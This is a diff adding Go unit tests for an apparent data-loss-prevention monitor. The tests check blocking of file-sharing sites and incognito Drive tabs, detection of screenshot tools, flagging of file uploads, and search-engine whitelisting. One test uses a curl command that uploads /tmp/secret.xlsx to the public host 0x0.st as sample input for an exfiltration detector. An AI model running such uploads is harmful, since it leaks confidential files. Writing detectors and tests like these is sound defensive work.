@@ -1,0 +1,159 @@
+package main
+
+import (
+	"testing"
+)
+
+func TestDomainBoundaryMatching(t *testing.T) {
+	if matchesDomainInURL("https://linux.com/docs", "x.com") {
+		t.Fatal("x.com falsely matched linux.com")
+	}
+	if matchesDomainInURL("https://sandbox.com/app", "box.com") {
+		t.Fatal("box.com falsely matched sandbox.com")
+	}
+	if !matchesDomainInURL("https://wormhole.app/upload", "wormhole.app") {
+		t.Fatal("wormhole.app failed to match")
+	}
+	if !matchesDomainInURL("https://sub.x.com/home", "x.com") {
+		t.Fatal("x.com failed to match sub.x.com")
+	}
+}
+
+func TestEvaluateWindowsBlockingAndAllowing(t *testing.T) {
+	cfgMgr := NewConfigManager()
+	cfgMgr.cfg.BlockedSites.IgnorePatterns = append(cfgMgr.cfg.BlockedSites.IgnorePatterns, "example-corp.com")
+	scanner := NewSessionScanner()
+	engine := NewEngine(cfgMgr, scanner)
+
+	// Should block wormhole.app title
+	res := engine.EvaluateWindows([]WindowInfo{
+		{ID: "1", WMClass: "Google-chrome", Title: "Wormhole - Simple, private file sharing - Google Chrome"},
+	})
+	if !res.Block {
+		t.Fatal("expected wormhole.app private file sharing title to be blocked")
+	}
+
+	// Should allow whitelisted work window
+	res2 := engine.EvaluateWindows([]WindowInfo{
+		{ID: "2", WMClass: "Google-chrome", Title: "Dashboard - example-corp.com - Google Chrome"},
+	})
+	if res2.Block {
+		t.Fatal("expected whitelisted work window not to be blocked")
+	}
+}
+
+func TestExtractGoogleAuthUserPrecedence(t *testing.T) {
+	u := "https://docs.google.com/spreadsheets/u/0/d/1Z5tPF9IghSOP_Ie7zRARb3V8yAswDeDstVswcVo9dLQ/edit?usp=dot_new&pli=1&authuser=1"
+	idx, ok := extractGoogleAuthUser(u)
+	if !ok || idx != 1 {
+		t.Fatalf("expected authuser=1 to override /u/0, got idx=%d ok=%v", idx, ok)
+	}
+}
+
+func TestScreenshotExecutableMatching(t *testing.T) {
+	// Headless chromium with CDPScreenshotNewSurface must NOT match
+	if tool := matchScreenshotExecutable([]byte("/home/user/chrome-headless-shell\x00--enable-features=CDPScreenshotNewSurface\x00")); tool != "" {
+		t.Fatalf("expected empty tool for chrome-headless-shell, got %q", tool)
+	}
+	// Idle flameshot tray daemon (no subcommand) must NOT match
+	if tool := matchScreenshotExecutable([]byte("/usr/bin/flameshot\x00")); tool != "" {
+		t.Fatalf("expected empty tool for idle flameshot daemon, got %q", tool)
+	}
+	// Active flameshot gui MUST match
+	if tool := matchScreenshotExecutable([]byte("/usr/bin/flameshot\x00gui\x00")); tool != "flameshot" {
+		t.Fatalf("expected flameshot for flameshot gui, got %q", tool)
+	}
+}
+
+func TestFileUploadWhitelistAndDetection(t *testing.T) {
+	cfgMgr := NewConfigManager()
+	cfgMgr.cfg.Uploads.WhitelistApps = []string{"slack"}
+	scanner := NewSessionScanner()
+	engine := NewEngine(cfgMgr, scanner)
+
+	// 1. Whitelisted desktop app (slack) should be excluded (return false)
+	flagged := engine.OnFileUploadDetected("file_picker", "/etc/hosts", "slack", []WindowInfo{
+		{ID: "10", WMClass: "slack", Title: "General - Slack", Focused: true},
+	})
+	if flagged {
+		t.Fatal("expected whitelisted Slack app upload to be excluded")
+	}
+
+	// 2. Local non-upload app (LibreOffice) should be excluded (return false)
+	flagged2 := engine.OnFileUploadDetected("file_picker", "/etc/hosts", "LibreOffice 7.3", []WindowInfo{
+		{ID: "11", WMClass: "libreoffice-calc", Title: "Sheet.xlsx - LibreOffice Calc", Focused: true},
+	})
+	if flagged2 {
+		t.Fatal("expected local LibreOffice file open to be excluded")
+	}
+
+	// 3. Non-whitelisted desktop app (telegram-desktop) should be flagged (return true)
+	flagged3 := engine.OnFileUploadDetected("file_picker", "/etc/hosts", "telegram-desktop", []WindowInfo{
+		{ID: "12", WMClass: "telegram-desktop", Title: "Telegram", Focused: true},
+	})
+	if !flagged3 {
+		t.Fatal("expected non-whitelisted Telegram upload to be flagged")
+	}
+}
+
+func TestIncognitoTabNameBlockingAndFFmpeg(t *testing.T) {
+	cfgMgr := NewConfigManager()
+	scanner := NewSessionScanner()
+	engine := NewEngine(cfgMgr, scanner)
+
+	// B2: Incognito Google Drive / Google Sheets must be blocked by tab name
+	res := engine.EvaluateWindows([]WindowInfo{
+		{ID: "20", WMClass: "Google-chrome", Title: "Home - Google Drive - Google Chrome (Incognito)"},
+	})
+	if !res.Block {
+		t.Fatal("expected Incognito Google Drive tab to be blocked")
+	}
+
+	// B3: ffmpeg without x11grab/pipewire must NOT trigger, with x11grab MUST trigger
+	if tool := matchScreenshotExecutable([]byte("/usr/bin/ffmpeg\x00-i\x00input.mp4\x00out.mp3\x00")); tool != "" {
+		t.Fatalf("expected normal ffmpeg transcode not to match, got %q", tool)
+	}
+	if tool := matchScreenshotExecutable([]byte("/usr/bin/ffmpeg\x00-f\x00x11grab\x00-i\x00:0.0\x00out.mp4\x00")); tool != "ffmpeg" {
+		t.Fatalf("expected ffmpeg x11grab to match, got %q", tool)
+	}
+
+	// CLI upload command matching
+	cliTool, cliFile := matchCLIUploadCommand([]byte("/usr/bin/curl\x00-F\x00file=@/tmp/secret.xlsx\x00https://0x0.st\x00"))
+	if cliTool != "curl" || cliFile != "/tmp/secret.xlsx" {
+		t.Fatalf("expected curl /tmp/secret.xlsx, got tool=%q file=%q", cliTool, cliFile)
+	}
+}
+
+func TestSearchEngineQueriesWhitelisted(t *testing.T) {
+	cfgMgr := NewConfigManager()
+	scanner := NewSessionScanner()
+	engine := NewEngine(cfgMgr, scanner)
+
+	searchWindows := []WindowInfo{
+		{ID: "30", WMClass: "Google-chrome", Title: "wormhole.app private file sharing - Google Search - Google Chrome"},
+		{ID: "31", WMClass: "firefox", Title: "wetransfer.com at DuckDuckGo - Mozilla Firefox"},
+		{ID: "32", WMClass: "Brave-browser", Title: "user@gmail.com - Brave Search - Brave"},
+		{ID: "33", WMClass: "Google-chrome", Title: "Google Drive login - Bing - Google Chrome (Incognito)"},
+		{ID: "34", WMClass: "firefox", Title: "facebook.com - Startpage Search - Private Browsing"},
+	}
+
+	res := engine.EvaluateWindows(searchWindows)
+	if res.Block {
+		t.Fatal("expected search engine queries not to be blocked")
+	}
+	if res.Warn {
+		t.Fatal("expected search engine queries not to trigger personal email warning")
+	}
+
+	if !isSearchEngineURL("https://www.google.co.in/search?q=wormhole.app") {
+		t.Fatal("expected google.co.in/search to be recognized as search engine URL")
+	}
+	if !isSearchEngineURL("https://duckduckgo.com/?t=ffab&q=wetransfer.com") {
+		t.Fatal("expected duckduckgo.com/?t=ffab&q= to be recognized as search engine URL")
+	}
+}
+
+
+
+
+
